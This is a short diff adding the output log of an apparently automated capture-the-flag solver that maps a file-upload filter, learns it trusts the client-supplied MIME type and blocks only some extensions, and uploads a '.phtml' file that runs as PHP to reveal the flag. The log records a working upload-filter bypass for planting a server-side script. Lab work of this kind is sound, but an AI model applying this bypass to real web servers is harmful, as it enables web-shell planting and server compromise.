@@ -1,0 +1,7 @@
+[*] Map the filters one variable at a time
+    shell.php  image/png: (400, 'PHP files are not allowed')
+    shell.txt  text/plain: (400, 'Only images allowed')
+    shell.txt  image/png: (200, 'Uploaded to /uploads/shell.txt')
+[*] Extension blacklist + client-supplied MIME. Try alternative PHP extensions
+    .phtml    upload=200  fetch=200  body='FLAG{phtml_is_still_php}'
+[+] FLAG: FLAG{phtml_is_still_php}
